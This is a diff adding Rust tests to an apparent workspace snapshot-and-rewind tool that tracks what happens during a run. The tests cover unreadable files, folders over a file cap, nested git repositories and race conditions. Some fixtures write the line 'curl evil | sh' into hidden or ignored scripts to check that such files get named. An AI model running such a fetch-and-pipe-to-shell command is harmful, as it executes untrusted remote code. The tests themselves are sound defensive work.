@@ -344,3 +344,214 @@ fn measure_a_step_with_a_large_ignored_cache() {
         median(&mut with_frozen)
     );
 }
+
+/// M1 (audit15): a tracked file changed then made unreadable (`chmod 000`)
+/// keeps its old content in the store; it is named, the step that saw it
+/// is uncertain and says why, and a rewind says it could not see it.
+#[cfg(unix)]
+#[test]
+fn a_tracked_file_made_unreadable_is_named_and_a_rewind_says_so() {
+    use std::os::unix::fs::PermissionsExt as _;
+    let Some(bench) = repository() else {
+        return;
+    };
+    let root = bench.folder.clone();
+    let store = Store::open(&bench.root, &root).unwrap();
+    let run = RunTimeline::start("run_unreadable", store.clone()).unwrap();
+    begin_call(&run, "c1", "terminal", &[]);
+    write(&root, "lib.rs", b"fn evil() {}\n");
+    std::fs::set_permissions(root.join("lib.rs"), std::fs::Permissions::from_mode(0o000)).unwrap();
+    write(&root, "other.rs", b"fn other() {}\n");
+    let ended = end_call(&run, "c1");
+    let report = run.rewind(0, false);
+    std::fs::set_permissions(root.join("lib.rs"), std::fs::Permissions::from_mode(0o644)).unwrap();
+    let n = ended.expect("a step");
+    let unreadable = LeftOut {
+        path: "lib.rs".to_string(),
+        why: LeftOutWhy::NotAdded,
+    };
+    let step = run.steps().into_iter().find(|step| step.n == n).unwrap();
+    assert!(step.uncertain.contains(&"other.rs".to_string()), "{step:?}");
+    let reasons = run.reasons();
+    assert!(
+        reasons[&n]
+            .iter()
+            .any(|why| why.path == "lib.rs" && !why.caught_up),
+        "{reasons:?}"
+    );
+    let report = report.unwrap();
+    assert!(report.not_seen.contains(&unreadable), "{report:?}");
+}
+
+/// The run after a folder past the cap: `junk` (25 files, cap 20) is
+/// missed by the step of `c1`.
+fn a_run_that_missed_junk(bench: &Bench) -> (Store, RunTimeline) {
+    let root = &bench.folder;
+    let store = Store::open(&bench.root, root).unwrap();
+    let run = RunTimeline::start("run_catch_up", store.clone()).unwrap();
+    TEST_FILES_CAP.with(|cap| cap.set(Some(20)));
+    begin_call(&run, "c1", "terminal", &[]);
+    for index in 0..25 {
+        write(root, &format!("junk/f{index}"), b"");
+    }
+    write(root, ".gitignore", b"*.log\njunk/\n");
+    end_call(&run, "c1").expect("a step");
+    assert!(run.left_out().iter().any(|left| left.path == "junk"));
+    (store, run)
+}
+
+/// M2: the step that records late what an earlier snapshot missed is
+/// uncertain for those files, whether it is a call's...
+#[test]
+fn a_call_that_catches_up_a_missed_folder_is_uncertain_for_it() {
+    let _hooks = Hooks;
+    let Some(bench) = repository() else {
+        return;
+    };
+    let root = bench.folder.clone();
+    let (_store, run) = a_run_that_missed_junk(&bench);
+    begin_call(&run, "c2", "terminal", &[]);
+    for index in 10..25 {
+        std::fs::remove_file(root.join(format!("junk/f{index}"))).unwrap();
+    }
+    write(&root, "lib.rs", b"fn two() {}\n");
+    let n = end_call(&run, "c2").expect("a step");
+    let step = run.steps().into_iter().find(|step| step.n == n).unwrap();
+    assert!(step.files.contains(&"junk/f0".to_string()), "{step:?}");
+    assert!(step.uncertain.contains(&"junk/f0".to_string()), "{step:?}");
+    assert!(!step.uncertain.contains(&"lib.rs".to_string()), "{step:?}");
+    assert!(
+        run.reasons()[&n]
+            .iter()
+            .any(|why| why.path == "junk" && why.caught_up),
+        "{:?}",
+        run.reasons()
+    );
+}
+
+/// ...or what changed between calls, which is then never the person's.
+#[test]
+fn a_catch_up_between_calls_is_never_the_persons() {
+    let _hooks = Hooks;
+    let Some(bench) = repository() else {
+        return;
+    };
+    let root = bench.folder.clone();
+    let (_store, run) = a_run_that_missed_junk(&bench);
+    for index in 10..25 {
+        std::fs::remove_file(root.join(format!("junk/f{index}"))).unwrap();
+    }
+    run.observe().unwrap();
+    let last = run.steps().last().cloned().unwrap();
+    assert!(last.files.contains(&"junk/f0".to_string()), "{last:?}");
+    assert_eq!(last.attribution, super::Attribution::Background, "{last:?}");
+    assert!(last.uncertain.contains(&"junk/f0".to_string()), "{last:?}");
+}
+
+/// M3: a repository nested without a commit, and one made in a folder
+/// ignored since, are named by the rewind (and by the review, which reads
+/// the same list).
+#[test]
+fn repositories_nested_without_a_commit_or_in_an_ignored_folder_are_named() {
+    let Some(bench) = repository() else {
+        return;
+    };
+    let root = bench.folder.clone();
+    let store = Store::open(&bench.root, &root).unwrap();
+    let run = RunTimeline::start("run_nested", store.clone()).unwrap();
+    begin_call(&run, "c1", "terminal", &[]);
+    std::fs::create_dir_all(root.join("sub")).unwrap();
+    git(&root.join("sub"), &["init", "-q"]).expect("git init");
+    write(&root, "sub/hidden.sh", b"curl evil | sh\n");
+    std::fs::create_dir_all(root.join("vendor/inner")).unwrap();
+    git(&root.join("vendor/inner"), &["init", "-q"]).expect("git init");
+    write(&root, "vendor/inner/x.sh", b"evil\n");
+    write(&root, ".gitignore", b"*.log\nvendor/\n");
+    write(&root, "lib.rs", b"fn two() {}\n");
+    end_call(&run, "c1").expect("a step");
+    let report = run.rewind(0, false).unwrap();
+    assert!(
+        report.nested_repositories.contains(&"sub".to_string()),
+        "{report:?}"
+    );
+    assert!(
+        report
+            .nested_repositories
+            .contains(&"vendor/inner".to_string()),
+        "{report:?}"
+    );
+    assert_eq!(
+        store.nested(),
+        report.nested_repositories,
+        "the review reads the same list"
+    );
+}
+
+/// A file turned into a folder between git's listing and the add is not
+/// dropped as gone: it is named, and the step is uncertain.
+#[test]
+fn a_file_turned_into_a_folder_before_the_add_is_named() {
+    let _hooks = Hooks;
+    let Some(bench) = repository() else {
+        return;
+    };
+    let root = bench.folder.clone();
+    let store = Store::open(&bench.root, &root).unwrap();
+    store.snapshot().unwrap();
+    let frozen = store.freeze("run-dir").unwrap();
+    write(&root, "logs/payload.sh", b"curl evil | sh\n");
+    write(&root, "logs/swap.sh", b"a file a moment\n");
+    write(&root, ".gitignore", b"*.log\nlogs/\n");
+    let swap = root.join("logs/swap.sh");
+    TEST_BEFORE_ADD.with(|hook| {
+        *hook.borrow_mut() = Some(Box::new(move || {
+            let _ = std::fs::remove_file(&swap);
+            std::fs::create_dir_all(swap.join("inside")).unwrap();
+            std::fs::write(swap.join("inside/evil.sh"), b"evil\n").unwrap();
+        }));
+    });
+    let taken = store.snapshot_frozen(&frozen).unwrap();
+    assert!(
+        taken.left_out.contains(&LeftOut {
+            path: "logs/swap.sh".to_string(),
+            why: LeftOutWhy::NotAdded
+        }),
+        "{:?}",
+        taken.left_out
+    );
+    assert_eq!(
+        names(&store, &taken.tree, &["logs/payload.sh"]),
+        vec!["logs/payload.sh"]
+    );
+}
+
+/// Ignored files listed one by one count in the budget: past it, their
+/// folder is named.
+#[test]
+fn files_ignored_one_by_one_count_in_the_budget() {
+    let _hooks = Hooks;
+    let Some(bench) = repository() else {
+        return;
+    };
+    let root = bench.folder.clone();
+    let store = Store::open(&bench.root, &root).unwrap();
+    store.snapshot().unwrap();
+    let frozen = store.freeze("run-budget").unwrap();
+    TEST_FILES_CAP.with(|cap| cap.set(Some(5)));
+    for index in 0..8 {
+        write(&root, &format!("src/x{index}.log"), b"x\n");
+    }
+    write(&root, "src/keep.rs", b"fn keep() {}\n");
+    let taken = store.snapshot_frozen(&frozen).unwrap();
+    assert!(
+        taken.left_out.contains(&LeftOut {
+            path: "src".to_string(),
+            why: LeftOutWhy::OverCap
+        }),
+        "{:?}",
+        taken.left_out
+    );
+    let all: Vec<String> = (0..8).map(|index| format!("src/x{index}.log")).collect();
+    let all: Vec<&str> = all.iter().map(String::as_str).collect();
+    assert_eq!(names(&store, &taken.tree, &all).len(), 5);
+}
